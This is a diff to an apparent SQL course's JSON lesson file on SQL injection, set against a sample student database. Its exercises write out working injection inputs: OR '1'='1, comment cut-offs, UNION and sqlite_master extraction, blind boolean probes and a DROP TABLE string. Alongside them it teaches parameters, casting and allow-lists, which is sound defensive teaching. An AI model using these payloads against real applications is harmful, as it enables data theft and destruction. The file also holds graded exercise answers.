@@ -1,6 +1,7 @@
 {
   "lesson": "sql-10-1",
   "db": "college",
+  "finished": true,
   "questions": [
     {
       "id": "sql-10-1-q1",
@@ -15,19 +16,37 @@
       "prompt": "A search page builds its SQL by gluing the typed name between quotes: SELECT name, city FROM students WHERE name = '<typed>'. A visitor types x' OR '1'='1 into the box. Write the exact query the server ends up running, and run it.",
       "examples": [
         {
-          "input": "The sample rows of students (open Show tables to see them).",
-          "output": "Asha Reddy | Hyderabad",
-          "why": "This is row 1 of the 20 rows the query returns on the sample data."
+          "rows": {
+            "students": [
+              1,
+              2
+            ]
+          },
+          "why": "'1' = '1' is true for every row, so both students come back.",
+          "input": "students\nstudent_id | name | city\n1 | Asha Reddy | Hyderabad\n2 | Ravi Kumar | Vijayawada",
+          "output": "name | city\nAsha Reddy | Hyderabad\nRavi Kumar | Vijayawada"
         },
         {
-          "input": "The sample rows of students (open Show tables to see them).",
-          "output": "Lakshmi Devi | Vijayawada",
-          "why": "This is row 11 of the 20 rows the query returns on the sample data."
+          "rows": {
+            "students": [
+              3,
+              11,
+              19
+            ]
+          },
+          "why": "No student is called x, but the OR still returns all three.",
+          "input": "students\nstudent_id | name | city\n3 | Priya Sharma | Hyderabad\n11 | Lakshmi Devi | Vijayawada\n19 | Swathi Reddy | Hyderabad",
+          "output": "name | city\nPriya Sharma | Hyderabad\nLakshmi Devi | Vijayawada\nSwathi Reddy | Hyderabad"
         },
         {
-          "input": "The sample rows of students (open Show tables to see them).",
-          "output": "Karthik Iyer | Chennai",
-          "why": "This is row 20 of the 20 rows the query returns on the sample data."
+          "rows": {
+            "students": [
+              20
+            ]
+          },
+          "why": "The one student comes back: the filter is gone.",
+          "input": "students\nstudent_id | name | city\n20 | Karthik Iyer | Chennai",
+          "output": "name | city\nKarthik Iyer | Chennai"
         }
       ],
       "hints": [
@@ -47,13 +66,213 @@
       "orderMatters": false,
       "starter": "SELECT *\nFROM students;",
       "mistake": {
-        "sql": "SELECT name, city FROM students\nWHERE name = 'x'' OR ''1''=''1';",
+        "sql": "SELECT name, city FROM students\nWHERE name = 'x'' OR ''1''=''1'",
         "why": "That is the safe, parameter version: the whole text is one value, so no student matches."
       }
     },
     {
-      "id": "sql-10-1-q2",
+      "id": "sql-10-1-q5",
       "display": "10.1.2",
+      "kind": "practice",
+      "title": "A comment cuts the rest",
+      "level": "Easy",
+      "db": "college",
+      "tables": [
+        "students"
+      ],
+      "prompt": "A page shows only CSE students: SELECT name, dept FROM students WHERE name = '<typed>' AND dept = 'CSE'. A visitor types Priya Sharma' -- into the box. Write the query that runs. Everything after -- is a comment.",
+      "examples": [
+        {
+          "rows": {
+            "students": [
+              3
+            ]
+          },
+          "why": "Priya Sharma is in ECE, but the dept test is inside the comment, so she is shown.",
+          "input": "students\nstudent_id | name | dept\n3 | Priya Sharma | ECE",
+          "output": "name | dept\nPriya Sharma | ECE"
+        },
+        {
+          "rows": {
+            "students": [
+              1,
+              3
+            ]
+          },
+          "why": "Asha Reddy is in CSE but has another name. Only Priya Sharma comes back.",
+          "input": "students\nstudent_id | name | dept\n1 | Asha Reddy | CSE\n3 | Priya Sharma | ECE",
+          "output": "name | dept\nPriya Sharma | ECE"
+        },
+        {
+          "rows": {
+            "students": [
+              5,
+              7
+            ]
+          },
+          "why": "No Priya Sharma here: no rows.",
+          "input": "students\nstudent_id | name | dept\n5 | Meena Iyer | CSE\n7 | Divya Menon | CIVIL",
+          "output": "name | dept\n(no rows)"
+        }
+      ],
+      "hints": [
+        "The typed quote closes the name; -- comments out the rest of the line.",
+        "The server's AND dept = 'CSE' never runs."
+      ],
+      "tutorial": {
+        "steps": [
+          "Write SELECT name, dept FROM students WHERE name = 'Priya Sharma'.",
+          "Then the typed -- and the rest the server adds: --' AND dept = 'CSE'."
+        ],
+        "why": "A comment lets an attacker cut off any check that comes after their text, like a department or a password test.",
+        "answer": "SELECT name, dept FROM students\nWHERE name = 'Priya Sharma' --' AND dept = 'CSE';"
+      },
+      "solution": "SELECT name, dept FROM students\nWHERE name = 'Priya Sharma' --' AND dept = 'CSE';",
+      "orderMatters": false,
+      "starter": "SELECT *\nFROM students;",
+      "mistake": {
+        "sql": "SELECT name, dept FROM students\nWHERE name = 'Priya Sharma' AND dept = 'CSE'",
+        "why": "This is the query the programmer meant. The typed -- removed the dept test."
+      }
+    },
+    {
+      "id": "sql-10-1-q6",
+      "display": "10.1.3",
+      "kind": "practice",
+      "title": "A filter that grows",
+      "level": "Easy",
+      "db": "college",
+      "tables": [
+        "students"
+      ],
+      "prompt": "A page lists students of one department: SELECT name, dept, year FROM students WHERE dept = '<typed>'. A visitor types ECE' OR year = '4. Write the query that runs (the server adds the last quote), with rows by name.",
+      "examples": [
+        {
+          "rows": {
+            "students": [
+              3,
+              4,
+              8
+            ]
+          },
+          "why": "Priya Sharma is in ECE. Arjun Naidu and Rahul Verma are in year 4 of other departments, and they come back too.",
+          "input": "students\nstudent_id | name | dept | year\n3 | Priya Sharma | ECE | 1\n4 | Arjun Naidu | MECH | 4\n8 | Rahul Verma | CSE | 4",
+          "output": "name | dept | year\nArjun Naidu | MECH | 4\nPriya Sharma | ECE | 1\nRahul Verma | CSE | 4"
+        },
+        {
+          "rows": {
+            "students": [
+              5,
+              11
+            ]
+          },
+          "why": "Lakshmi Devi is in ECE; Meena Iyer is in CSE year 1, so she is left out.",
+          "input": "students\nstudent_id | name | dept | year\n5 | Meena Iyer | CSE | 1\n11 | Lakshmi Devi | ECE | 3",
+          "output": "name | dept | year\nLakshmi Devi | ECE | 3"
+        },
+        {
+          "rows": {
+            "students": [
+              1,
+              2
+            ]
+          },
+          "why": "Neither is in ECE or year 4: no rows.",
+          "input": "students\nstudent_id | name | dept | year\n1 | Asha Reddy | CSE | 2\n2 | Ravi Kumar | CSE | 3",
+          "output": "name | dept | year\n(no rows)"
+        }
+      ],
+      "hints": [
+        "The typed quote ends 'ECE'; OR year = '4 is new SQL.",
+        "The server's closing quote finishes '4'."
+      ],
+      "tutorial": {
+        "steps": [
+          "Write WHERE dept = 'ECE'.",
+          "Add OR year = '4' from the typed text.",
+          "ORDER BY name."
+        ],
+        "why": "The attacker did not need OR 1 = 1: any OR they add widens the filter to rows the page should not show.",
+        "answer": "SELECT name, dept, year FROM students\nWHERE dept = 'ECE' OR year = '4'\nORDER BY name;"
+      },
+      "solution": "SELECT name, dept, year FROM students\nWHERE dept = 'ECE' OR year = '4'\nORDER BY name;",
+      "orderMatters": true,
+      "starter": "SELECT *\nFROM students;",
+      "mistake": {
+        "sql": "SELECT name, dept, year FROM students\nWHERE dept = 'ECE'\nORDER BY name",
+        "why": "This is the normal page. The typed OR year = 4 adds more students."
+      }
+    },
+    {
+      "id": "sql-10-1-q7",
+      "display": "10.1.4",
+      "kind": "practice",
+      "title": "Turn typed text into a number",
+      "level": "Easy",
+      "db": "college",
+      "tables": [
+        "students"
+      ],
+      "prompt": "A page lists the students of one year, and someone typed 2 OR 1=1. Instead of gluing, turn the typed text into a number with CAST('2 OR 1=1' AS INTEGER), and return name and year of the students of that year, by name.",
+      "examples": [
+        {
+          "rows": {
+            "students": [
+              1,
+              6,
+              9
+            ]
+          },
+          "why": "CAST keeps the leading 2 and drops the rest. Asha Reddy, Naveen Gupta and Sneha Patil are in year 2.",
+          "input": "students\nstudent_id | name | year\n1 | Asha Reddy | 2\n6 | Naveen Gupta | 2\n9 | Sneha Patil | 2",
+          "output": "name | year\nAsha Reddy | 2\nNaveen Gupta | 2\nSneha Patil | 2"
+        },
+        {
+          "rows": {
+            "students": [
+              1,
+              2
+            ]
+          },
+          "why": "Ravi Kumar is in year 3; only Asha Reddy is in year 2.",
+          "input": "students\nstudent_id | name | year\n1 | Asha Reddy | 2\n2 | Ravi Kumar | 3",
+          "output": "name | year\nAsha Reddy | 2"
+        },
+        {
+          "rows": {
+            "students": [
+              3,
+              4
+            ]
+          },
+          "why": "No student here is in year 2: no rows.",
+          "input": "students\nstudent_id | name | year\n3 | Priya Sharma | 1\n4 | Arjun Naidu | 4",
+          "output": "name | year\n(no rows)"
+        }
+      ],
+      "hints": [
+        "CAST(text AS INTEGER) reads the number at the start of the text.",
+        "The rest of the text is thrown away, never run."
+      ],
+      "tutorial": {
+        "steps": [
+          "WHERE year = CAST('2 OR 1=1' AS INTEGER).",
+          "ORDER BY name."
+        ],
+        "why": "A value that must be a number should be turned into a number before it is used; then nothing typed can become SQL.",
+        "answer": "SELECT name, year FROM students\nWHERE year = CAST('2 OR 1=1' AS INTEGER)\nORDER BY name;"
+      },
+      "solution": "SELECT name, year FROM students\nWHERE year = CAST('2 OR 1=1' AS INTEGER)\nORDER BY name;",
+      "orderMatters": true,
+      "starter": "SELECT *\nFROM students;",
+      "mistake": {
+        "sql": "SELECT name, year FROM students\nWHERE year = 2 OR 1=1\nORDER BY name",
+        "why": "That is the glued version: OR 1=1 returns every student."
+      }
+    },
+    {
+      "id": "sql-10-1-q2",
+      "display": "10.1.5",
       "kind": "practice",
       "title": "The same text as a parameter",
       "level": "Medium",
@@ -64,19 +283,34 @@
       "prompt": "With a parameter, the database treats the typed text x' OR '1'='1 as one plain value. Count how many students have exactly that name: write the value as a SQL string (double each quote inside it) and return the count as matches.",
       "examples": [
         {
-          "input": "name = 'x'' OR ''1''=''1'",
-          "output": "0",
-          "why": "Two quotes inside a string mean one quote character, so this looks for the literal name x' OR '1'='1."
+          "rows": {
+            "students": [
+              1,
+              2,
+              3
+            ]
+          },
+          "why": "Two quotes inside a string mean one quote character, so this looks for the literal name x' OR '1'='1: 0.",
+          "input": "students\nstudent_id | name\n1 | Asha Reddy\n2 | Ravi Kumar\n3 | Priya Sharma",
+          "output": "matches\n0"
         },
         {
-          "input": "42 students in the table",
-          "output": "0",
-          "why": "No student has that odd name, so the count is 0."
+          "rows": {
+            "students": [
+              20
+            ]
+          },
+          "why": "No student has that odd name, so the count is 0.",
+          "input": "students\nstudent_id | name\n20 | Karthik Iyer",
+          "output": "matches\n0"
         },
         {
-          "input": "the glued version: name = 'x' OR '1' = '1'",
-          "output": "0",
-          "why": "Glued, the same text matched all 42. As data it matches none."
+          "rows": {
+            "students": []
+          },
+          "why": "With no students the count is 0 too. Glued, the same text matched every row.",
+          "input": "students\nstudent_id | name\n(no rows)",
+          "output": "matches\n0"
         }
       ],
       "hints": [
@@ -95,85 +329,54 @@
       "orderMatters": false,
       "starter": "SELECT *\nFROM students;",
       "mistake": {
-        "sql": "SELECT COUNT(*) AS matches FROM students\nWHERE name = 'x' OR '1' = '1';",
-        "why": "This is the glued query: it counts all 42 students."
-      }
-    },
-    {
-      "id": "sql-10-1-q3",
-      "display": "10.1.3",
-      "kind": "practice",
-      "title": "A UNION that leaks emails",
-      "level": "Hard",
-      "db": "college",
-      "tables": [
-        "students"
-      ],
-      "prompt": "The same page shows two columns, name and city. A visitor types: ' UNION SELECT email, cgpa FROM students WHERE dept = 'ECE. The server adds its closing quote at the end. Write the query that runs and see what the page would show.",
-      "examples": [
-        {
-          "input": "The sample rows of students (open Show tables to see them).",
-          "output": "lakshmi.devi@college.example | 9.4",
-          "why": "This is row 2 of the 5 rows the query returns on the sample data."
-        },
-        {
-          "input": "The sample rows of students (open Show tables to see them).",
-          "output": "swathi.reddy@college.example | 8.6",
-          "why": "This is row 4 of the 5 rows the query returns on the sample data."
-        },
-        {
-          "input": "The sample rows of students (open Show tables to see them).",
-          "output": "teja.varma@college.example | 7.6",
-          "why": "This is row 5 of the 5 rows the query returns on the sample data."
-        }
-      ],
-      "hints": [
-        "The typed quote closes name = '' right away.",
-        "The server's own closing quote ends the injected string after IT."
-      ],
-      "tutorial": {
-        "steps": [
-          "Start with SELECT name, city FROM students WHERE name = ''",
-          "Then the typed UNION SELECT email, cgpa FROM students WHERE dept = 'ECE",
-          "End with the server's quote, giving dept = 'ECE'."
-        ],
-        "why": "UNION lets an attacker attach any query with the same number of columns, so any table can leak through one search box.",
-        "answer": "SELECT name, city FROM students WHERE name = ''\nUNION\nSELECT email, cgpa FROM students WHERE dept = 'ECE';"
-      },
-      "solution": "SELECT name, city FROM students WHERE name = ''\nUNION\nSELECT email, cgpa FROM students WHERE dept = 'ECE';",
-      "orderMatters": false,
-      "starter": "SELECT *\nFROM students;",
-      "mistake": {
-        "sql": "SELECT name, city FROM students\nUNION\nSELECT email, cgpa FROM students WHERE dept = 'ECE';",
-        "why": "Without name = '' the real names are listed too; that is not what the glued query runs."
+        "sql": "SELECT COUNT(*) AS matches FROM students\nWHERE name = 'x' OR '1' = '1'",
+        "why": "This is the glued query: it counts every student."
       }
     },
     {
       "id": "sql-10-1-q4",
-      "display": "10.1.4",
-      "kind": "assignment",
+      "display": "10.1.6",
+      "kind": "practice",
       "title": "Numbers can be injected too",
       "level": "Medium",
       "db": "college",
       "tables": [
         "students"
       ],
-      "prompt": "Assignment: a profile page glues a number into WHERE student_id = <typed>, with no quotes. Return one row with three counts: normal (typed 5), glued (typed 5 OR 1 = 1, glued into the SQL) and parameter (the same text 5 OR 1 = 1 passed as one string value).",
+      "prompt": "A profile page glues a number into WHERE student_id = <typed>, with no quotes. Return one row with three counts: normal (typed 5), glued (typed 5 OR 1 = 1, glued into the SQL) and parameter (the same text 5 OR 1 = 1 passed as one string value).",
       "examples": [
         {
-          "input": "The sample rows of students (open Show tables to see them).",
-          "output": "1 | 20 | 0",
-          "why": "This is the one row the query returns on the sample data."
+          "rows": {
+            "students": [
+              1,
+              5,
+              9
+            ]
+          },
+          "why": "Student 5 is here: normal 1. Glued, every row: 3. As one value, nothing matches: 0.",
+          "input": "students\nstudent_id\n1\n5\n9",
+          "output": "normal | glued | parameter\n1 | 3 | 0"
         },
         {
-          "input": "The sample rows of students (open Show tables to see them).",
-          "output": "1 | 20 | 0",
-          "why": "This is the one row the query returns on the sample data."
+          "rows": {
+            "students": [
+              2,
+              3
+            ]
+          },
+          "why": "No student 5: normal 0, but glued still returns both rows.",
+          "input": "students\nstudent_id\n2\n3",
+          "output": "normal | glued | parameter\n0 | 2 | 0"
         },
         {
-          "input": "The sample rows of students (open Show tables to see them).",
-          "output": "1 | 20 | 0",
-          "why": "This is the one row the query returns on the sample data."
+          "rows": {
+            "students": [
+              5
+            ]
+          },
+          "why": "Normal and glued both find 1 here; the parameter finds none.",
+          "input": "students\nstudent_id\n5",
+          "output": "normal | glued | parameter\n1 | 1 | 0"
         }
       ],
       "hints": [
@@ -194,8 +397,340 @@
       "orderMatters": false,
       "starter": "SELECT *\nFROM students;",
       "mistake": {
-        "sql": "SELECT\n  (SELECT COUNT(*) FROM students WHERE student_id = 5) AS normal,\n  (SELECT COUNT(*) FROM students WHERE student_id = 5 OR 1 = 1) AS glued,\n  (SELECT COUNT(*) FROM students WHERE student_id = 5) AS parameter;",
+        "sql": "SELECT\n  (SELECT COUNT(*) FROM students WHERE student_id = 5) AS normal,\n  (SELECT COUNT(*) FROM students WHERE student_id = 5 OR 1 = 1) AS glued,\n  (SELECT COUNT(*) FROM students WHERE student_id = 5) AS parameter",
         "why": "Passing 5 is not the same as passing the whole typed text."
+      }
+    },
+    {
+      "id": "sql-10-1-q8",
+      "display": "10.1.7",
+      "kind": "practice",
+      "title": "A search that reveals hidden marks",
+      "level": "Medium",
+      "db": "college",
+      "tables": [
+        "students"
+      ],
+      "prompt": "A search page finds names that contain the typed text: SELECT name, city FROM students WHERE name LIKE '%<typed>%'. It never shows cgpa. A visitor types %' AND cgpa > 9 AND name LIKE '% to learn who has a cgpa above 9. Write the query that runs.",
+      "examples": [
+        {
+          "rows": {
+            "students": [
+              3,
+              11,
+              15
+            ]
+          },
+          "why": "Priya Sharma (9.1) and Lakshmi Devi (9.4) are above 9; Anjali Nair has exactly 9.0, so she is left out.",
+          "input": "students\nstudent_id | name | city | cgpa\n3 | Priya Sharma | Hyderabad | 9.1\n11 | Lakshmi Devi | Vijayawada | 9.4\n15 | Anjali Nair | Bengaluru | 9",
+          "output": "name | city\nPriya Sharma | Hyderabad\nLakshmi Devi | Vijayawada"
+        },
+        {
+          "rows": {
+            "students": [
+              1,
+              2
+            ]
+          },
+          "why": "Nobody here is above 9: no rows. That tells the attacker something too.",
+          "input": "students\nstudent_id | name | city | cgpa\n1 | Asha Reddy | Hyderabad | 8.7\n2 | Ravi Kumar | Vijayawada | 7.9",
+          "output": "name | city\n(no rows)"
+        },
+        {
+          "rows": {
+            "students": [
+              11
+            ]
+          },
+          "why": "Lakshmi Devi, 9.4.",
+          "input": "students\nstudent_id | name | city | cgpa\n11 | Lakshmi Devi | Vijayawada | 9.4",
+          "output": "name | city\nLakshmi Devi | Vijayawada"
+        }
+      ],
+      "hints": [
+        "'%%' matches every name, so the LIKE tests do nothing.",
+        "The typed AND cgpa > 9 is the real filter."
+      ],
+      "tutorial": {
+        "steps": [
+          "Start from WHERE name LIKE '%",
+          "Add the typed %' AND cgpa > 9 AND name LIKE '%",
+          "End with the server's %'."
+        ],
+        "why": "The page shows only names and cities, but by choosing the filter the attacker learns a column the page hides.",
+        "answer": "SELECT name, city FROM students\nWHERE name LIKE '%%' AND cgpa > 9 AND name LIKE '%%';"
+      },
+      "solution": "SELECT name, city FROM students\nWHERE name LIKE '%%' AND cgpa > 9 AND name LIKE '%%';",
+      "orderMatters": false,
+      "starter": "SELECT *\nFROM students;",
+      "mistake": {
+        "sql": "SELECT name, city FROM students\nWHERE name LIKE '%%'' AND cgpa > 9 AND name LIKE ''%%'",
+        "why": "This is the parameter version: one odd value that no name contains."
+      }
+    },
+    {
+      "id": "sql-10-1-q9",
+      "display": "10.1.8",
+      "kind": "practice",
+      "title": "Reading the list of tables",
+      "level": "Medium",
+      "db": "college",
+      "tables": [
+        "students"
+      ],
+      "prompt": "The search page runs SELECT name, city FROM students WHERE name = '<typed>'. A visitor types x' UNION SELECT name, type FROM sqlite_master WHERE type = 'table' AND name <> ' to see which tables exist. Write the query that runs (the server adds the last quote).",
+      "examples": [
+        {
+          "rows": {
+            "students": [
+              1,
+              2
+            ]
+          },
+          "why": "No student is called x, so only the table list shows: courses, departments, marks and students.",
+          "input": "students\nstudent_id | name | city\n1 | Asha Reddy | Hyderabad\n2 | Ravi Kumar | Vijayawada",
+          "output": "name | city\ncourses | table\ndepartments | table\nmarks | table\nstudents | table"
+        },
+        {
+          "rows": {
+            "students": []
+          },
+          "why": "An empty students table changes nothing: the list comes from sqlite_master.",
+          "input": "students\nstudent_id | name | city\n(no rows)",
+          "output": "name | city\ncourses | table\ndepartments | table\nmarks | table\nstudents | table"
+        },
+        {
+          "rows": {
+            "students": [
+              5,
+              7
+            ]
+          },
+          "why": "The answer does not depend on the student rows: the same four tables.",
+          "input": "students\nstudent_id | name | city\n5 | Meena Iyer | Chennai\n7 | Divya Menon | Bengaluru",
+          "output": "name | city\ncourses | table\ndepartments | table\nmarks | table\nstudents | table"
+        }
+      ],
+      "hints": [
+        "The typed quote ends the name; UNION adds a second query.",
+        "The server's closing quote ends name <> ''."
+      ],
+      "tutorial": {
+        "steps": [
+          "Write SELECT name, city FROM students WHERE name = 'x'.",
+          "UNION SELECT name, type FROM sqlite_master WHERE type = 'table' AND name <> ''."
+        ],
+        "why": "With the table names known, the attacker can aim the next UNION at any table: marks, or a table of passwords.",
+        "answer": "SELECT name, city FROM students WHERE name = 'x'\nUNION\nSELECT name, type FROM sqlite_master\nWHERE type = 'table' AND name <> '';"
+      },
+      "solution": "SELECT name, city FROM students WHERE name = 'x'\nUNION\nSELECT name, type FROM sqlite_master\nWHERE type = 'table' AND name <> '';",
+      "orderMatters": false,
+      "starter": "SELECT *\nFROM students;",
+      "mistake": {
+        "sql": "SELECT name, city FROM students WHERE name = 'x'\nUNION\nSELECT name, type FROM sqlite_master",
+        "why": "With no WHERE, the index the departments key made is listed too; that is not the query the typed text builds."
+      }
+    },
+    {
+      "id": "sql-10-1-q3",
+      "display": "10.1.9",
+      "kind": "practice",
+      "title": "A UNION that leaks emails",
+      "level": "Hard",
+      "db": "college",
+      "tables": [
+        "students"
+      ],
+      "prompt": "The same page shows two columns, name and city. A visitor types: ' UNION SELECT email, cgpa FROM students WHERE dept = 'ECE. The server adds its closing quote at the end. Write the query that runs and see what the page would show.",
+      "examples": [
+        {
+          "rows": {
+            "students": [
+              3,
+              11
+            ]
+          },
+          "why": "Both are in ECE: their emails and cgpa fill the name and city columns.",
+          "input": "students\nstudent_id | name | dept | city | cgpa | email\n3 | Priya Sharma | ECE | Hyderabad | 9.1 | priya.sharma@college.example\n11 | Lakshmi Devi | ECE | Vijayawada | 9.4 | lakshmi.devi@college.example",
+          "output": "name | city\nlakshmi.devi@college.example | 9.4\npriya.sharma@college.example | 9.1"
+        },
+        {
+          "rows": {
+            "students": [
+              1,
+              3
+            ]
+          },
+          "why": "Asha Reddy is in CSE, so only Priya Sharma leaks.",
+          "input": "students\nstudent_id | name | dept | city | cgpa | email\n1 | Asha Reddy | CSE | Hyderabad | 8.7 | asha.reddy@college.example\n3 | Priya Sharma | ECE | Hyderabad | 9.1 | priya.sharma@college.example",
+          "output": "name | city\npriya.sharma@college.example | 9.1"
+        },
+        {
+          "rows": {
+            "students": [
+              12,
+              16
+            ]
+          },
+          "why": "Kiran Rao has no email, so a NULL leaks with his 7.4; Teja Varma leaks his email.",
+          "input": "students\nstudent_id | name | dept | city | cgpa | email\n12 | Kiran Rao | ECE | Warangal | 7.4 | NULL\n16 | Teja Varma | ECE | Visakhapatnam | 7.6 | teja.varma@college.example",
+          "output": "name | city\nNULL | 7.4\nteja.varma@college.example | 7.6"
+        }
+      ],
+      "hints": [
+        "The typed quote closes name = '' right away.",
+        "The server's own closing quote ends the injected string after ECE."
+      ],
+      "tutorial": {
+        "steps": [
+          "Start with SELECT name, city FROM students WHERE name = ''",
+          "Then the typed UNION SELECT email, cgpa FROM students WHERE dept = 'ECE",
+          "End with the server's quote, giving dept = 'ECE'."
+        ],
+        "why": "UNION lets an attacker attach any query with the same number of columns, so any table can leak through one search box.",
+        "answer": "SELECT name, city FROM students WHERE name = ''\nUNION\nSELECT email, cgpa FROM students WHERE dept = 'ECE';"
+      },
+      "solution": "SELECT name, city FROM students WHERE name = ''\nUNION\nSELECT email, cgpa FROM students WHERE dept = 'ECE';",
+      "orderMatters": false,
+      "starter": "SELECT *\nFROM students;",
+      "mistake": {
+        "sql": "SELECT name, city FROM students\nUNION\nSELECT email, cgpa FROM students WHERE dept = 'ECE'",
+        "why": "Without name = '' the real names are listed too; that is not what the glued query runs."
+      }
+    },
+    {
+      "id": "sql-10-1-q10",
+      "display": "10.1.10",
+      "kind": "practice",
+      "title": "Only known sort columns",
+      "level": "Hard",
+      "db": "college",
+      "tables": [
+        "students"
+      ],
+      "prompt": "A page glues the typed sort word after ORDER BY, and a visitor typed cgpa; DROP TABLE students. Instead, map the typed text with CASE: 'cgpa' sorts by cgpa, 'year' by year, anything else by name. Return name and cgpa of the ECE students, writing the typed text as one quoted value in the CASE.",
+      "examples": [
+        {
+          "rows": {
+            "students": [
+              3,
+              11,
+              12
+            ]
+          },
+          "why": "The typed text is not cgpa or year, so the rows are sorted by name: Kiran Rao, Lakshmi Devi, Priya Sharma.",
+          "input": "students\nstudent_id | name | dept | year | cgpa\n3 | Priya Sharma | ECE | 1 | 9.1\n11 | Lakshmi Devi | ECE | 3 | 9.4\n12 | Kiran Rao | ECE | 2 | 7.4",
+          "output": "name | cgpa\nKiran Rao | 7.4\nLakshmi Devi | 9.4\nPriya Sharma | 9.1"
+        },
+        {
+          "rows": {
+            "students": [
+              16,
+              19
+            ]
+          },
+          "why": "Sorted by name: Swathi Reddy before Teja Varma, though his cgpa is lower.",
+          "input": "students\nstudent_id | name | dept | year | cgpa\n16 | Teja Varma | ECE | 4 | 7.6\n19 | Swathi Reddy | ECE | 1 | 8.6",
+          "output": "name | cgpa\nSwathi Reddy | 8.6\nTeja Varma | 7.6"
+        },
+        {
+          "rows": {
+            "students": [
+              1,
+              11
+            ]
+          },
+          "why": "Asha Reddy is in CSE. Only Lakshmi Devi is left.",
+          "input": "students\nstudent_id | name | dept | year | cgpa\n1 | Asha Reddy | CSE | 2 | 8.7\n11 | Lakshmi Devi | ECE | 3 | 9.4",
+          "output": "name | cgpa\nLakshmi Devi | 9.4"
+        }
+      ],
+      "hints": [
+        "Only words you list in the CASE can choose a column.",
+        "Anything else, attack or typo, falls to ELSE name."
+      ],
+      "tutorial": {
+        "steps": [
+          "Filter dept = 'ECE'.",
+          "ORDER BY CASE 'cgpa; DROP TABLE students' WHEN 'cgpa' THEN cgpa WHEN 'year' THEN year ELSE name END."
+        ],
+        "why": "A column name cannot be a parameter, so the safe way is an allow-list: the typed text only picks from columns you wrote yourself.",
+        "answer": "SELECT name, cgpa FROM students\nWHERE dept = 'ECE'\nORDER BY CASE 'cgpa; DROP TABLE students'\n  WHEN 'cgpa' THEN cgpa\n  WHEN 'year' THEN year\n  ELSE name\nEND;"
+      },
+      "solution": "SELECT name, cgpa FROM students\nWHERE dept = 'ECE'\nORDER BY CASE 'cgpa; DROP TABLE students'\n  WHEN 'cgpa' THEN cgpa\n  WHEN 'year' THEN year\n  ELSE name\nEND;",
+      "orderMatters": true,
+      "starter": "SELECT *\nFROM students;",
+      "mistake": {
+        "sql": "SELECT name, cgpa FROM students\nWHERE dept = 'ECE'\nORDER BY cgpa",
+        "why": "This trusts the first word the visitor typed. The text did not match cgpa, so the page should sort by name."
+      }
+    },
+    {
+      "id": "sql-10-1-q11",
+      "display": "Assignment 10.1",
+      "kind": "assignment",
+      "title": "One bit at a time",
+      "level": "Hard",
+      "db": "college",
+      "tables": [
+        "students"
+      ],
+      "prompt": "The search page runs SELECT name, city FROM students WHERE name = '<typed>'. An attacker types x' OR (SELECT cgpa FROM students WHERE student_id = 11) > 9 OR 'a'='b. If the page shows rows, they learn that student 11 has a cgpa above 9. Write the query that runs (the server adds the last quote), with rows by name.",
+      "examples": [
+        {
+          "rows": {
+            "students": [
+              1,
+              11
+            ]
+          },
+          "why": "Student 11, Lakshmi Devi, has 9.4, so the middle test is true for every row: both come back.",
+          "input": "students\nstudent_id | name | city | cgpa\n1 | Asha Reddy | Hyderabad | 8.7\n11 | Lakshmi Devi | Vijayawada | 9.4",
+          "output": "name | city\nAsha Reddy | Hyderabad\nLakshmi Devi | Vijayawada"
+        },
+        {
+          "rows": {
+            "students": [
+              1,
+              2
+            ]
+          },
+          "why": "Student 11 is not here: the subquery gives NULL, no test is true, and the page is empty.",
+          "input": "students\nstudent_id | name | city | cgpa\n1 | Asha Reddy | Hyderabad | 8.7\n2 | Ravi Kumar | Vijayawada | 7.9",
+          "output": "name | city\n(no rows)"
+        },
+        {
+          "rows": {
+            "students": [
+              3,
+              11,
+              19
+            ]
+          },
+          "why": "True again, so all three rows show. The answer is yes: above 9.",
+          "input": "students\nstudent_id | name | city | cgpa\n3 | Priya Sharma | Hyderabad | 9.1\n11 | Lakshmi Devi | Vijayawada | 9.4\n19 | Swathi Reddy | Hyderabad | 8.6",
+          "output": "name | city\nLakshmi Devi | Vijayawada\nPriya Sharma | Hyderabad\nSwathi Reddy | Hyderabad"
+        }
+      ],
+      "hints": [
+        "The subquery's answer is the same for every row.",
+        "'a' = 'b' is false; it only uses up the server's closing quote."
+      ],
+      "tutorial": {
+        "steps": [
+          "Write WHERE name = 'x'.",
+          "Add OR (SELECT cgpa FROM students WHERE student_id = 11) > 9.",
+          "Add OR 'a' = 'b' and ORDER BY name."
+        ],
+        "why": "Even a page that shows nothing secret leaks a yes or no with each request. Asked many times, the answers spell out any value.",
+        "answer": "SELECT name, city FROM students\nWHERE name = 'x'\n  OR (SELECT cgpa FROM students WHERE student_id = 11) > 9\n  OR 'a' = 'b'\nORDER BY name;"
+      },
+      "solution": "SELECT name, city FROM students\nWHERE name = 'x'\n  OR (SELECT cgpa FROM students WHERE student_id = 11) > 9\n  OR 'a' = 'b'\nORDER BY name;",
+      "orderMatters": true,
+      "starter": "SELECT *\nFROM students;",
+      "mistake": {
+        "sql": "SELECT name, city FROM students\nWHERE name = 'x'\n  OR (SELECT cgpa FROM students WHERE student_id = 11) > 9.5\n  OR 'a' = 'b'\nORDER BY name",
+        "why": "9.5 is a different question from the one typed; the attacker asked about 9."
       }
     }
   ]
